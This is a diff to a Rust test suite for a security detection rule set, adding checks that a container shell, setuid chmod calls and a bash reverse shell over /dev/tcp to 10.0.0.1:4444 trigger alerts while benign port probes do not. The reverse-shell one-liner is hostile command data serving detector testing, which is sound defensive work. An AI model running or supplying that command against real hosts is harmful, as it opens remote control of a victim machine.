@@ -27,6 +27,7 @@ fn ids(a: &[Alert]) -> Vec<&str> {
 fn every_builtin_rule_fires_once() {
     let mut got = alerts("detections.ndjson");
     let more = alerts("probes.ndjson");
+    assert!(more[1].event.body.summary().contains("bash -i"));
     assert_eq!(more[0].rule_id, "shell-in-container");
     got.extend(more.into_iter().skip(1));
     let want: Vec<String> = RuleSet::builtin().rules.into_iter().map(|r| r.id).collect();
@@ -119,6 +120,17 @@ fn argument_rules() {
         ("chmod-setuid", "chmod", &["chmod", "-R", "g+s", "/srv"]),
         ("chmod-setuid", "chmod", &["chmod", "+s", "/bin/sh"]),
     ];
+    assert!(
+        fired(
+            "bash",
+            &[
+                "bash",
+                "-c",
+                "0<&196;exec 196<>/dev/tcp/10.0.0.1/4444; sh <&196 >&196 2>&196"
+            ]
+        )
+        .contains(&"reverse-shell".to_owned())
+    );
     for (rule, comm, args) in cases {
         let got = fired(comm, args);
         assert!(got.iter().any(|r| r == rule), "{args:?} gave {got:?}");
@@ -128,6 +140,7 @@ fn argument_rules() {
             "bash",
             &["bash", "-c", "timeout 1 bash -c '</dev/tcp/db/5432'"],
         ),
+        ("bash", &["bash", "-c", "echo > /dev/tcp/db/5432"]),
         ("nc", &["nc", "-zv", "db", "5432"]),
         ("socat", &["socat", "TCP-LISTEN:80,fork", "TCP:web:80"]),
         ("sh", &["sh", "-c", "curl -s http://x | shasum"]),
